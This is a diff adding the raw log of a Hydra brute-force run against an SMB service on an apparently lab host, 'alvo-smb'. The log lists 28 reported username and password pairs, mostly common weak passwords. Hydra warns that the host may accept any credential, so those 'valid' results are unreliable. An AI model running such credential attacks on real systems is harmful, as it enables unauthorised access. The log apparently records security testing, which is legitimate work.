@@ -1,0 +1,64 @@
+[WARNING] Workgroup was not specified, using "WORKGROUP"
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-11-29 04:26:45
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 30 login tries (l:3/p:10), ~2 tries per task
+[DATA] attacking smb2://alvo-smb:445/
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: ana   password: admin
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: ana   password: senha
+[445][smb2] host: alvo-smb   misc: (null)   login: ana   password: senha123
+[445][smb2] host: alvo-smb   misc: (null)   login: ana   password: ana123
+[445][smb2] host: alvo-smb   misc: (null)   login: ana   password: password
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: ana   password: 123456
+[445][smb2] host: alvo-smb   misc: (null)   login: ana   password: teste123
+[445][smb2] host: alvo-smb   misc: (null)   login: admin   password: 123456
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: ana   password: qwerty
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: admin   password: 12345678
+[445][smb2] host: alvo-smb   misc: (null)   login: admin   password: password
+[445][smb2] host: alvo-smb   misc: (null)   login: ana   password: msfadmin
+[445][smb2] host: alvo-smb   misc: (null)   login: ana   password: 12345678
+[445][smb2] host: alvo-smb   misc: (null)   login: admin   password: senha
+[445][smb2] host: alvo-smb   misc: (null)   login: admin   password: senha123
+[445][smb2] host: alvo-smb   misc: (null)   login: admin   password: ana123
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: carlos   password: 123456
+[445][smb2] host: alvo-smb   misc: (null)   login: admin   password: admin
+[445][smb2] host: alvo-smb   misc: (null)   login: admin   password: msfadmin
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: admin   password: teste123
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: carlos   password: senha
+[445][smb2] host: alvo-smb   misc: (null)   login: carlos   password: senha123
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: admin   password: qwerty
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: carlos   password: msfadmin
+[445][smb2] host: alvo-smb   misc: (null)   login: carlos   password: password
+[445][smb2] host: alvo-smb   misc: (null)   login: carlos   password: ana123
+[445][smb2] host: alvo-smb   misc: (null)   login: carlos   password: admin
+[WARNING] 172.18.0.5 might accept any credential
+[445][smb2] host: alvo-smb   misc: (null)   login: carlos   password: qwerty
+1 of 1 target successfully completed, 28 valid passwords found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-11-29 04:26:45
